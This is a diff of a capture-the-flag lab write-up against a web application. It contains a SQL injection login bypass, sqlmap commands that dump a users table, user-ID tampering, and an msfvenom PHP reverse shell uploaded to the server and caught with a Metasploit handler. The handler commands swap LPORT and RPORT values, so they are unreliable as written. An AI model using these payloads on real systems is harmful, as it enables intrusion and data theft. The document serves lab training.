@@ -1,14 +1,14 @@
-Situation - An IP address is provided from which 4 flags can be found
+**Situation -** An IP address is provided from which 4 flags can be found
 
-Goal - Use SQL injection, php injection, cookie manipulation, and a reverse shell to get the flags
+**Goal -** Use SQL injection, php injection, cookie manipulation, and a reverse shell to get the flags
 
-Solution - 
+**Solution -** 
 
-Flag 1:
+**Flag 1:**
 
 The first flag is found simply by navigating to the site and viewing the 'robots.txt' file.  This file will display rules for web crawlers and can give important information.
 
-Flag 2:
+**Flag 2:**
 
 The second flag is found by sql injection.  In the username and password field we can type: '='
 
@@ -67,11 +67,25 @@ Return records of specific table
 sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --columns -T users --dump
 
 
-Flag 3 - 
-Now that we know there is SQL injection in the login page.  In the url we can see the website passes a php query parameter id.  By changing the ID in the parameter, we can change users and switch until we find an admin.  
+**Flag 3 - **
+Now that we know there is SQL injection in the login page.  In the url we can see the website passes a php query parameter id.  By changing the ID in the parameter, we can change users and switch until we find an admin.  Once we find an admin we can login with the username and the previous sql injection.
 
 172.30.74.115/gigantic/profile.php?id=32
 
+**Flag 4 -**
+For the last flag, we need to upload a php file that can connect back to our machine.  I used msfvenom to create a shell and upload the file via the upload.php page.  Run the file with the URL:
+
+172.30.74.115/gigantic/profile.php?id=1
+
+msfvenom instructions
+
+msfvenom -p php/reverse_php LHOST={local ip} LPORT = 4444 -f raw > phpshell.php
+
+msfconsole
+use exploit/multi/handler
+set LPORT {local ip}
+set RPORT 4444
+run
 
 
 
